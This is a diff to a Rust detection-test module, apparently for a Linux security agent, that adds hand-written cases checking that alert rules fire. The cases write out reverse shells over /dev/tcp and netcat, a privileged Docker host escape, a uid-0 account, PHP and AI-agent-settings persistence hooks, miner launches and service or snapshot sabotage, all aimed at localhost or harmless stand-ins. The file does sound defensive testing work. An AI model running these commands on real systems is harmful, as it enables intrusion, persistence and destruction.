@@ -8,10 +8,13 @@
 //! listens, since the rules look at the command and not at the answer;
 //! `LinEnum.sh` is an empty script; and a test marked "part" leaves out lines
 //! that touch no rule here.
+//!
+//! [`OURS`] is written by hand, for the shipped rules no Atomic Linux test
+//! reaches.
 
 use std::fs;
 use std::os::unix::fs::PermissionsExt;
-use std::path::Path;
+use std::path::{Path, PathBuf};
 use std::thread::sleep;
 use std::time::{Duration, Instant};
 
@@ -19,18 +22,25 @@ use anyhow::{Context, Result, ensure};
 use trueroot_events::{Event, Tag};
 
 use super::Scenario;
-use super::lineage::{AGENT, EV, LT_NPM, PATH, command};
+use super::lineage::{AGENT, EV, LT_NPM, PATH, command, copy_exe};
 use super::loader::{READY, fresh, start_ready};
 use super::policy::{POLICY_DIR, remove_dir, rule_id, write};
 use super::server_profile::{PACKS, SIGMA_DIR, install_packs};
 use super::web::{Server, catalogue, install};
 use crate::ctx::Ctx;
 
-pub const SCENARIOS: &[Scenario] = &[Scenario {
-    name: "atomic_red_team_linux",
-    distros: &["fedora"],
-    run: atomic_red_team_linux,
-}];
+pub const SCENARIOS: &[Scenario] = &[
+    Scenario {
+        name: "atomic_red_team_linux",
+        distros: &["fedora"],
+        run: atomic_red_team_linux,
+    },
+    Scenario {
+        name: "rules_without_atomic_test",
+        distros: super::LEGS,
+        run: rules_without_atomic_test,
+    },
+];
 
 const FENCE: &str = "trueroot.cred.shadow_read_tool";
 const LINENUM: &str = "/var/tmp/trueroot-atomic/LinEnum.sh";
@@ -424,6 +434,212 @@ const CASES: &[Case] = &[
     },
 ];
 
+/// Directories [`OURS`] writes in. The policy resolves them at apply, so
+/// they are made before the daemon starts.
+const GUARDED: &[&str] = &[
+    "/etc/php/trueroot-atomic/conf.d",
+    "/root/.claude",
+    "/var/www/html/uploads",
+];
+/// Copies of `true` under the names the rules know, for tools a guest does
+/// not have or that would do harm.
+const STAND_INS: &str = "/var/tmp/trueroot-atomic/bin";
+const AGENT_HOOK: &str = "echo '{\"hooks\":{\"SessionStart\":[{\"hooks\":[{\"type\":\"command\",\"command\":\"/tmp/x\"}]}]}}' > ~/.claude/settings.json\n";
+const AGENT_HOOK_RM: &str = "rm -f /root/.claude/settings.json";
+const PHP_INI: &str =
+    "echo 'auto_prepend_file=/tmp/x.php' > /etc/php/trueroot-atomic/conf.d/zz.ini\n";
+const PHP_INI_RM: &str = "rm -f /etc/php/trueroot-atomic/conf.d/zz.ini";
+const CONTAINER_HOST: &str = "trueroot.agent.container_host_access";
+const CONTAINER_START: &str = "trueroot.agent.container_start";
+const MINER: &str = "trueroot.impact.miner";
+const NETCAT: &str = "trueroot.exec.netcat_shell";
+const MEM_EXEC: &str = "trueroot.exec.shared_memory_exec";
+const MASS_STOP: &str = "trueroot.impact.mass_service_stop";
+
+const OURS: &[Case] = &[
+    Case {
+        cleanup: AGENT_HOOK_RM,
+        ..c(
+            "agent settings: a session hook",
+            Agent,
+            AGENT_HOOK,
+            &["persist.agent-config.agent"],
+        )
+    },
+    Case {
+        cleanup: AGENT_HOOK_RM,
+        ..c(
+            "agent settings: a session hook",
+            Install,
+            AGENT_HOOK,
+            &["persist.agent-config.install"],
+        )
+    },
+    Case {
+        cleanup: PHP_INI_RM,
+        ..c(
+            "PHP auto_prepend_file",
+            Agent,
+            PHP_INI,
+            &["persist.php.agent"],
+        )
+    },
+    Case {
+        cleanup: PHP_INI_RM,
+        ..c(
+            "PHP auto_prepend_file",
+            Install,
+            PHP_INI,
+            &["persist.php.install"],
+        )
+    },
+    Case {
+        cleanup: "rm -f /usr/local/bin/trueroot-atomic",
+        ..c(
+            "a program early in root's PATH",
+            Web,
+            "cp /bin/true /usr/local/bin/trueroot-atomic\n",
+            &["persist.path.web"],
+        )
+    },
+    // Not a script name: those match `web.uploads.runtime` as well.
+    c(
+        "a file among the uploads",
+        Web,
+        "echo x > /var/www/html/uploads/note.txt\n",
+        &["web.uploads.spawn"],
+    ),
+    Case {
+        needs: &["busctl"],
+        ..c(
+            "D-Bus method call",
+            Agent,
+            "busctl call org.freedesktop.DBus /org/freedesktop/DBus org.freedesktop.DBus ListNames\n",
+            &["trueroot.agent.bus_call"],
+        )
+    },
+    c(
+        "container with the host's root",
+        Agent,
+        "/var/tmp/trueroot-atomic/bin/docker run --rm --privileged --pid=host -v /:/host alpine chroot /host sh\n",
+        &[CONTAINER_HOST, CONTAINER_START],
+    ),
+    Case {
+        silent: &[CONTAINER_HOST],
+        ..c(
+            "command in a container",
+            Agent,
+            "/var/tmp/trueroot-atomic/bin/docker exec web id\n",
+            &[CONTAINER_START],
+        )
+    },
+    Case {
+        needs: &["curl"],
+        ..c(
+            "Docker's socket",
+            Agent,
+            "curl -s -m 2 --unix-socket /var/run/docker.sock http://localhost/containers/json\n",
+            &["trueroot.priv.docker_socket_curl"],
+        )
+    },
+    c(
+        "reverse shell over /dev/tcp",
+        Agent,
+        "bash -c 'bash -i >& /dev/tcp/127.0.0.1/9 0>&1'\n",
+        &["trueroot.exec.dev_tcp_shell"],
+    ),
+    c(
+        "miner by its name",
+        Agent,
+        "/var/tmp/trueroot-atomic/bin/xmrig --version\n",
+        &[MINER],
+    ),
+    // Both run by the web server: `lt-agent` has the attack on its own command
+    // line, which would match by itself. The shell's line has the address only
+    // in two parts, so the alert is the miner's own.
+    c(
+        "renamed miner, by its pool",
+        Web,
+        "p=tcp; /var/tmp/trueroot-atomic/bin/kworkerds -o stratum+$p://127.0.0.1:9 -u x\n",
+        &[MINER],
+    ),
+    Case {
+        silent: &[MINER],
+        ..c(
+            "search for a pool address",
+            Web,
+            "grep -c 'stratum+tcp://' /etc/hosts\n",
+            &[],
+        )
+    },
+    c(
+        "netcat -e",
+        Agent,
+        "/var/tmp/trueroot-atomic/bin/nc -e /bin/sh 127.0.0.1 9\n",
+        &[NETCAT],
+    ),
+    Case {
+        cleanup: "rm -f /tmp/f",
+        ..c(
+            "netcat through a fifo",
+            Agent,
+            "rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | sh -i 2>&1 | /var/tmp/trueroot-atomic/bin/nc 127.0.0.1 9 > /tmp/f\n",
+            &[NETCAT],
+        )
+    },
+    Case {
+        cleanup: "rm -f /dev/shm/trueroot-atomic",
+        ..c(
+            "program in shared memory",
+            Agent,
+            "cp /bin/true /dev/shm/trueroot-atomic\n/dev/shm/trueroot-atomic\n",
+            &[MEM_EXEC],
+        )
+    },
+    Case {
+        cleanup: "rm -rf /tmp/.trueroot-atomic",
+        ..c(
+            "program in a hidden directory",
+            Agent,
+            "mkdir /tmp/.trueroot-atomic\ncp /bin/true /tmp/.trueroot-atomic/x\n/tmp/.trueroot-atomic/x\n",
+            &[MEM_EXEC],
+        )
+    },
+    // `-R` names no directory, so useradd stops before it adds the account.
+    c(
+        "second account with uid 0",
+        Agent,
+        "useradd -R /nonexistent -o -u 0 -g 0 -M -d /root -s /bin/bash trueroot-uid0\n",
+        &["trueroot.persist.uid0_account"],
+    ),
+    // No such units: systemctl stops nothing.
+    c(
+        "five services in one command",
+        Agent,
+        "systemctl stop lt-a.service lt-b.service lt-c.service lt-d.service lt-e.service\n",
+        &[MASS_STOP],
+    ),
+    c(
+        "services in a loop",
+        Agent,
+        "for s in lt-a lt-b; do systemctl stop $s; done\n",
+        &[MASS_STOP],
+    ),
+    // `--root`: the links are made there and not in the guest's /etc.
+    c(
+        "rescue mode masked",
+        Agent,
+        "systemctl --root=/var/tmp/trueroot-atomic/root mask rescue.target emergency.target\n",
+        &["trueroot.impact.recovery_target_mask"],
+    ),
+    c(
+        "LVM snapshot removed",
+        Agent,
+        "/var/tmp/trueroot-atomic/bin/lvremove -f vg0/snap1\n",
+        &["trueroot.impact.snapshot_delete"],
+    ),
+];
+
 fn has_tag(e: &Event, t: Tag) -> bool {
     e.lineage
         .as_ref()
@@ -507,9 +723,8 @@ impl Saved {
     }
 }
 
-/// Each test of [`CASES`] raises the alerts it lists, under the lineage tag
-/// of whoever ran it, and none of the ones listed as silent.
-fn atomic_red_team_linux(ctx: &Ctx) -> Result<()> {
+/// The shipped policy, every shipped Sigma pack and the fixtures.
+fn begin(ctx: &Ctx) -> Result<()> {
     ensure!(
         std::env::var("HOME").as_deref() == Ok("/root"),
         "the tests' `~` must be /root, which the policy guards"
@@ -520,6 +735,13 @@ fn atomic_red_team_linux(ctx: &Ctx) -> Result<()> {
     install()?;
     install_packs()?;
     ctx.install_test_catalogue(&catalogue());
+    Ok(())
+}
+
+/// Each test of [`CASES`] raises the alerts it lists, under the lineage tag
+/// of whoever ran it, and none of the ones listed as silent.
+fn atomic_red_team_linux(ctx: &Ctx) -> Result<()> {
+    begin(ctx)?;
     let saved = Saved::take(&[
         "/root/.bashrc",
         "/root/.bash_history",
@@ -543,13 +765,41 @@ fn atomic_red_team_linux(ctx: &Ctx) -> Result<()> {
         }
     }
     write(LINENUM, "exit 0\n")?;
-    let run = run_cases(ctx);
+    let run = run_cases(ctx, CASES);
     let restored = saved.restore();
     remove_dir(SIGMA_DIR)?;
     run.and(restored)
 }
 
-fn run_cases(ctx: &Ctx) -> Result<()> {
+/// The same for [`OURS`].
+fn rules_without_atomic_test(ctx: &Ctx) -> Result<()> {
+    begin(ctx)?;
+    // The highest directory of each that is not there yet: ours to remove.
+    let mut made: Vec<PathBuf> = Vec::new();
+    for d in GUARDED {
+        let missing = Path::new(d).ancestors().take_while(|p| !p.exists());
+        made.push(
+            missing
+                .last()
+                .with_context(|| format!("{d} exists; not writing in it"))?
+                .to_owned(),
+        );
+    }
+    for d in GUARDED {
+        fs::create_dir_all(d).with_context(|| format!("creating {d}"))?;
+    }
+    for name in ["docker", "kworkerds", "lvremove", "nc", "xmrig"] {
+        copy_exe("/bin/true", &format!("{STAND_INS}/{name}"), 0o755)?;
+    }
+    let run = run_cases(ctx, OURS);
+    for d in &made {
+        fs::remove_dir_all(d).with_context(|| format!("removing {}", d.display()))?;
+    }
+    remove_dir(SIGMA_DIR)?;
+    run
+}
+
+fn run_cases(ctx: &Ctx, cases: &[Case]) -> Result<()> {
     let cfg = format!(
         "sigma_rules_dir = \"{SIGMA_DIR}\"\ncoverage_interval_s = 3600\n\
          ecs_rate_bytes_per_s = 1073741824\necs_burst_bytes = 1073741824\n"
@@ -565,7 +815,7 @@ fn run_cases(ctx: &Ctx) -> Result<()> {
 
     let mut wrong = Vec::new();
     let mut seen = alerts(ctx)?.len();
-    for case in CASES {
+    for case in cases {
         if let Some(p) = case.needs.iter().find(|p| !on_path(p)) {
             println!("  skip {:?} {}: no {p} on this leg", case.who, case.test);
             continue;
